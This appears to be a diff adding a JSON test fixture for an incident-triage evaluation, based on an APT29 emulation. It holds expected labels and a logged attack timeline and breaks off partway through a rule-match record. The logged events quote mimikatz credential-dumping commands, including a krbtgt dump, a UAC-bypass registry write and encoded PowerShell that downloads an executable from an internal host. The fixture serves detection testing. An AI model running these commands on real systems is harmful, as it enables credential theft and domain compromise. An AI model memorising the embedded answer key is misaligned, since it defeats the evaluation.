@@ -1,0 +1,2580 @@
+{
+  "incident_key": "APT29-DAY2",
+  "split": "test",
+  "category": "multi_stage",
+  "expected": {
+    "techniques": [
+      "T1021",
+      "T1021.001",
+      "T1098",
+      "T1136.002"
+    ],
+    "tactic": "multi-stage",
+    "actions": [
+      "isolate_host",
+      "reset_password"
+    ]
+  },
+  "requests": [
+    {
+      "about_label": true,
+      "request": {
+        "tenant_id": "46407a94-3422-4290-84f9-244500165896",
+        "incident": {
+          "id": "b78ed1bc-fcc9-54e4-83aa-0648fd1fbbdb",
+          "number": 1,
+          "title": "Privilege escalation or evasion on UTICA",
+          "severity": "critical",
+          "status": "new",
+          "risk_score": 51,
+          "techniques": [
+            "T1003.001",
+            "T1021.002",
+            "T1021.006",
+            "T1047",
+            "T1053.005",
+            "T1059",
+            "T1059.001",
+            "T1059.003",
+            "T1078",
+            "T1105",
+            "T1547.001",
+            "T1548.002",
+            "T1550.003",
+            "T1562.002",
+            "T1569.002"
+          ],
+          "tactics": [
+            "command-and-control",
+            "credential-access",
+            "defense-evasion",
+            "execution",
+            "initial-access",
+            "lateral-movement",
+            "persistence",
+            "privilege-escalation"
+          ],
+          "first_seen": "2020-05-02T07:53:41.000Z",
+          "last_seen": "2020-05-02T08:17:24.000Z"
+        },
+        "entities": [
+          {
+            "ref": "7aa88965-d9c4-5502-b140-c0ee42274c89",
+            "type": "asset",
+            "name": "UTICA",
+            "role": "involved",
+            "facts": {
+              "criticality": "medium",
+              "role": "workstation",
+              "resolved": true
+            }
+          },
+          {
+            "ref": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+            "type": "asset",
+            "name": "NEWYORK",
+            "role": "involved",
+            "facts": {
+              "criticality": "critical",
+              "role": "domain_controller",
+              "resolved": true
+            }
+          },
+          {
+            "ref": "4d19ad0e-aa96-5048-bd87-d16abe55db0b",
+            "type": "identity",
+            "name": "DMEVALS\\dschrute",
+            "role": "involved",
+            "facts": {
+              "privileged": false,
+              "kind": "user"
+            }
+          },
+          {
+            "ref": "da7513c5-059d-5a77-b432-75b0fb508450",
+            "type": "identity",
+            "name": "DMEVALS\\mscott",
+            "role": "involved",
+            "facts": {
+              "privileged": false,
+              "kind": "user"
+            }
+          }
+        ],
+        "events": [
+          {
+            "ref": "59adcedb-3b25-5d7f-bacb-625541f68e06",
+            "time": "2020-05-02T07:53:41.000Z",
+            "host": "UTICA",
+            "action": "scheduled_task_created",
+            "summary": "scheduled_task_created · by DMEVALS\\dschrute · \\OneDrive Standalone Update Task-S-1-5-21-1719095684-3458891352-3955206944-1108",
+            "techniques": [
+              "T1053.005"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3",
+            "time": "2020-05-02T07:54:33.000Z",
+            "host": "NEWYORK",
+            "action": "share_access",
+            "summary": "share_access · by DMEVALS\\NEWYORK$ · \\\\*\\IPC$",
+            "techniques": [
+              "T1021.002"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "024fc75f-b196-54ee-a980-563a5cf25ee5",
+            "time": "2020-05-02T07:55:27.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "0c241b97-a51d-5980-a471-432ca8f6808b",
+            "time": "2020-05-02T07:55:27.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "c27dd7c8-683a-5e6e-aa1b-fc8d5aa828c2",
+            "time": "2020-05-02T07:55:27.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "8264c9d1-a7a8-5f3b-ad9f-56c055ecfc06",
+            "time": "2020-05-02T07:55:27.379Z",
+            "host": "UTICA",
+            "action": "registry_value_set",
+            "summary": "registry_value_set · C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe · HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WebCache",
+            "techniques": [
+              "T1547.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "61041b41-bc57-5224-bacc-23be19df2c9d",
+            "time": "2020-05-02T07:55:31.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "6f1a6966-fc45-52f5-befd-fa6983473348",
+            "time": "2020-05-02T07:55:31.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "18d2538f-0ae2-5b14-a638-f83c11a80066",
+            "time": "2020-05-02T07:55:32.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "903e2bb2-f4e6-50cd-b01f-8581a4cd927b",
+            "time": "2020-05-02T07:55:32.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "114616d0-158d-5a93-a06a-302df5b010fa",
+            "time": "2020-05-02T07:55:37.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "53bc732a-cdcb-5ceb-a093-85e7b4fbee66",
+            "time": "2020-05-02T07:55:37.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "782e59f3-feee-5790-bb65-b51b4158c3d8",
+            "time": "2020-05-02T07:55:37.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "01911556-feb3-584a-8118-58733888e243",
+            "time": "2020-05-02T07:57:18.000Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\UTICA$ · \"cmd\"",
+            "techniques": [
+              "T1059.003"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "37d33c76-8242-5317-ab97-5f2082dfd6b8",
+            "time": "2020-05-02T07:57:18.016Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by NT AUTHORITY\\SYSTEM · \"cmd\"",
+            "techniques": [
+              "T1059.003"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a",
+            "time": "2020-05-02T07:58:05.000Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\dschrute · \"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+            "techniques": [
+              "T1548.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "f1232897-b9cb-550a-8243-3f237f8ef3d0",
+            "time": "2020-05-02T07:58:05.209Z",
+            "host": "UTICA",
+            "action": "registry_value_set",
+            "summary": "registry_value_set · C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe · HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108_Classes\\Folder\\shell\\open\\command\\DelegateExecute",
+            "techniques": [
+              "T1548.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "334a7a2b-d5eb-50c3-89e8-59646f098e52",
+            "time": "2020-05-02T07:58:06.000Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\dschrute · \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAIAA9ACAAewAkAHQAcgB1AGUAfQA7ACQATQBTAD0AWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAVQBUA",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f",
+            "time": "2020-05-02T07:58:06.668Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\dschrute · \"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAIAA9ACAAewAkAHQAcgB1AGUAfQA7ACQATQBTAD0AWwBTAHkAcwB0AGUAbQAuAFQAZQB4AHQALgBFAG4AYwBvAGQAaQBuAGcAXQA6ADoAVQBUA",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "6b9b70ef-35eb-597d-ac69-4c1eb87ed50a",
+            "time": "2020-05-02T07:58:07.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "7c8d540d-13fd-5909-8cb1-c42d6866f283",
+            "time": "2020-05-02T07:58:07.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "8c7df9fd-fcce-5587-9d02-4df953053bc4",
+            "time": "2020-05-02T07:58:07.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "b479d1b5-1653-563c-a253-54481718bd5c",
+            "time": "2020-05-02T07:58:07.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "e6b51574-e629-58b3-bb48-00f132ba7a9b",
+            "time": "2020-05-02T07:58:07.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "6e7c2362-369d-5437-8cc5-f8d90e16010b",
+            "time": "2020-05-02T07:58:08.629Z",
+            "host": "UTICA",
+            "action": "registry_key_event",
+            "summary": "registry_key_event · C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe · HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108_Classes\\Folder\\shell\\open\\command",
+            "techniques": [
+              "T1548.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "48b1b44f-b224-5669-bf8c-d09e13bc8bcf",
+            "time": "2020-05-02T07:58:12.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "d5baeb0a-924a-5e2e-a82e-2d73ff16a5b6",
+            "time": "2020-05-02T07:58:12.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "a5011bf8-f37e-5ef2-b328-79f2831cafb2",
+            "time": "2020-05-02T07:58:52.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "0f0c1266-f277-544b-9de0-e30457d17a9b",
+            "time": "2020-05-02T07:59:04.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001",
+              "T1105"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "05a18741-60de-567f-b96a-c324d1eeffd4",
+            "time": "2020-05-02T07:59:09.000Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\UTICA$ · powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAuADEANgA4AC4AMAAuADQAOgA4ADAAOAAwAC8AbQAiACwAIgBtAC4AZQB4AGUAIgApADsAIAAkAFAAcgBvAGMAZQBzAHMASQBuAGYAbwAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBEAGkA",
+            "techniques": [
+              "T1059.001",
+              "T1047"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "542aa91a-67c1-5b5a-94d8-a6980127c23c",
+            "time": "2020-05-02T07:59:09.928Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\dschrute · powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQAcAA6AC8ALwAxADkAMgAuADEANgA4AC4AMAAuADQAOgA4ADAAOAAwAC8AbQAiACwAIgBtAC4AZQB4AGUAIgApADsAIAAkAFAAcgBvAGMAZQBzAHMASQBuAGYAbwAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBEAG",
+            "techniques": [
+              "T1059.001",
+              "T1047"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "0b1e9e9a-b5e7-50e2-be2e-eb6cd412e8d5",
+            "time": "2020-05-02T07:59:10.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1003.001",
+              "T1105"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "de8d2eb5-b05c-55de-9fc0-759c0dbe111d",
+            "time": "2020-05-02T07:59:10.000Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\dschrute · \"m.exe\" privilege::debug sekurlsa::logonpasswords exit",
+            "techniques": [
+              "T1003.001"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "a25c485c-694f-55b5-85ae-7eef6d45e551",
+            "time": "2020-05-02T07:59:10.752Z",
+            "host": "UTICA",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\dschrute · \"m.exe\" privilege::debug sekurlsa::logonpasswords exit",
+            "techniques": [
+              "T1003.001"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "5c608865-c1ea-5c61-8d48-201a6ce7c06a",
+            "time": "2020-05-02T08:00:32.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "81d07d3b-5dfc-5493-ac37-1f92794915b8",
+            "time": "2020-05-02T08:00:32.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "f2864a4a-94e6-5224-ba4b-a105e3e00aa1",
+            "time": "2020-05-02T08:00:32.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "c4c5f4e8-4756-5a28-bacf-02847f543306",
+            "time": "2020-05-02T08:01:13.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "9edebf20-5b49-509b-9142-73d466a19887",
+            "time": "2020-05-02T08:01:20.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "eab0b4b7-7c09-5944-9515-17710b2ea9f0",
+            "time": "2020-05-02T08:01:20.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "fc35c30b-73f9-5225-8e5e-93577eb0c32d",
+            "time": "2020-05-02T08:01:20.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "4a98ade8-acb3-55f8-b976-6febf53acf8b",
+            "time": "2020-05-02T08:02:45.000Z",
+            "host": "UTICA",
+            "action": "explicit_credential_logon",
+            "summary": "explicit_credential_logon · by DMEVALS\\dschrute · C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe ·  target mscott",
+            "techniques": [
+              "T1078"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "27a756a2-b0e5-504e-9b9e-dfd9b9c76aba",
+            "time": "2020-05-02T08:03:47.000Z",
+            "host": "UTICA",
+            "action": "explicit_credential_logon",
+            "summary": "explicit_credential_logon · by DMEVALS\\dschrute · C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe ·  target mscott",
+            "techniques": [
+              "T1078"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "3c27239d-1351-540f-a88d-78d3436b39f8",
+            "time": "2020-05-02T08:03:47.000Z",
+            "host": "NEWYORK",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\mscott",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "10b9f550-6e1b-5d91-96c5-f75779b26851",
+            "time": "2020-05-02T08:04:25.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1003.001"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5",
+            "time": "2020-05-02T08:04:25.000Z",
+            "host": "NEWYORK",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\mscott · \"C:\\Windows\\System32\\m.exe\" privilege::debug \"lsadump::lsa /inject /name:krbtgt\" exit",
+            "techniques": [
+              "T1003.001",
+              "T1021.006"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4",
+            "time": "2020-05-02T08:04:25.616Z",
+            "host": "NEWYORK",
+            "action": "process_start",
+            "summary": "process_start · by DMEVALS\\mscott · \"C:\\Windows\\System32\\m.exe\" privilege::debug \"lsadump::lsa /inject /name:krbtgt\" exit",
+            "techniques": [
+              "T1003.001",
+              "T1021.006"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "4a20931c-1586-58a7-9310-4571f1d045d5",
+            "time": "2020-05-02T08:04:55.000Z",
+            "host": "UTICA",
+            "action": "explicit_credential_logon",
+            "summary": "explicit_credential_logon · by DMEVALS\\dschrute · C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe ·  target mscott",
+            "techniques": [
+              "T1078"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "740e60cf-dbee-5a99-be8c-06d97b54107e",
+            "time": "2020-05-02T08:05:23.000Z",
+            "host": "NEWYORK",
+            "action": "share_access",
+            "summary": "share_access · by DMEVALS\\NEWYORK$ · \\\\*\\IPC$",
+            "techniques": [
+              "T1021.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "330703c2-0e82-5616-9c57-be6d79274eb9",
+            "time": "2020-05-02T08:10:50.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by DMEVALS\\dschrute",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "7b6b4d0c-8467-501f-9e9c-1be8a6110974",
+            "time": "2020-05-02T08:11:47.334Z",
+            "host": "UTICA",
+            "action": "registry_key_event",
+            "summary": "registry_key_event · C:\\windows\\System32\\svchost.exe · HKLM\\System\\CurrentControlSet\\Services\\EventLog\\State\\6005BT",
+            "techniques": [
+              "T1562.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "cda93d61-03aa-5f34-93e7-7590133ae99d",
+            "time": "2020-05-02T08:11:47.334Z",
+            "host": "UTICA",
+            "action": "registry_key_event",
+            "summary": "registry_key_event · C:\\windows\\System32\\svchost.exe · HKLM\\System\\CurrentControlSet\\Services\\EventLog\\State\\RunHistory",
+            "techniques": [
+              "T1562.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "ee69f8b7-ecee-592d-9893-570e0ef6b829",
+            "time": "2020-05-02T08:12:29.298Z",
+            "host": "UTICA",
+            "action": "registry_value_set",
+            "summary": "registry_value_set · C:\\windows\\System32\\svchost.exe · HKLM\\System\\CurrentControlSet\\Services\\EventLog\\System\\mrxsmb\\ParameterMessageFile",
+            "techniques": [
+              "T1562.002"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "84452a00-15fb-59cf-98c5-cbb728af18da",
+            "time": "2020-05-02T08:13:16.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "aa5885c0-66ad-5c6f-84d4-4124328294a2",
+            "time": "2020-05-02T08:13:16.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "347043c5-1ace-5667-b9ba-ee6db61c883f",
+            "time": "2020-05-02T08:13:17.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "88261a28-4cee-5710-baf7-e410c4b13789",
+            "time": "2020-05-02T08:13:17.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "9578d72f-2b31-5087-bd67-c9a1cf241bb7",
+            "time": "2020-05-02T08:13:17.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "b35ab05e-86b5-55f8-9273-26407574d6fa",
+            "time": "2020-05-02T08:13:17.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "cd2b587d-514a-5d31-8016-92ae2ed3c0c0",
+            "time": "2020-05-02T08:13:17.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "0206300f-5944-5b72-b6ed-9a2ae3547d05",
+            "time": "2020-05-02T08:13:23.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "09341ef2-1e7b-5005-978d-444e88bc297a",
+            "time": "2020-05-02T08:13:23.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "7c8660c8-29b0-5625-854a-b35b59949acc",
+            "time": "2020-05-02T08:13:23.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "49d7b464-0f9e-5586-b881-9dfb1a14799b",
+            "time": "2020-05-02T08:13:24.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1059.001"
+            ],
+            "role": "member"
+          },
+          {
+            "ref": "e772edae-19d9-5ed7-943b-34c189a0e7ea",
+            "time": "2020-05-02T08:16:41.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1003.001",
+              "T1059.001",
+              "T1550.003"
+            ],
+            "role": "trigger"
+          },
+          {
+            "ref": "2c39d353-68a0-50ca-94c3-780e1f23fd2d",
+            "time": "2020-05-02T08:17:24.000Z",
+            "host": "UTICA",
+            "action": "script_block",
+            "summary": "script_block · by NT AUTHORITY\\SYSTEM",
+            "techniques": [
+              "T1003.001",
+              "T1059.001",
+              "T1550.003"
+            ],
+            "role": "trigger"
+          }
+        ],
+        "matches": [
+          {
+            "ref": "b4ce78b5-31ca-4fcb-8f56-a4d3877e9060",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "0c241b97-a51d-5980-a471-432ca8f6808b"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "6c89244e-644d-426f-9e5b-f2be938d86a9",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "903e2bb2-f4e6-50cd-b01f-8581a4cd927b"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "c0faf699-f32b-43de-89a5-4120660a5881",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "53bc732a-cdcb-5ceb-a093-85e7b4fbee66"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "fcbf0e45-d133-48ae-8f65-55b8f5f1dc73",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "782e59f3-feee-5790-bb65-b51b4158c3d8"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "053b1bf9-7299-4d23-99da-34fc1f0116b9",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "cmd.exe by DMEVALS\\UTICA$ on UTICA",
+                "event_id": "01911556-feb3-584a-8118-58733888e243"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "56e42611-557e-4aed-9710-72160b3467af",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "cmd.exe by NT AUTHORITY\\SYSTEM on UTICA",
+                "event_id": "37d33c76-8242-5317-ab97-5f2082dfd6b8"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "50f5f17b-13c6-4f22-87fe-dab9b8778334",
+            "rule_id": "R2_EXEC_THEN_EVASION",
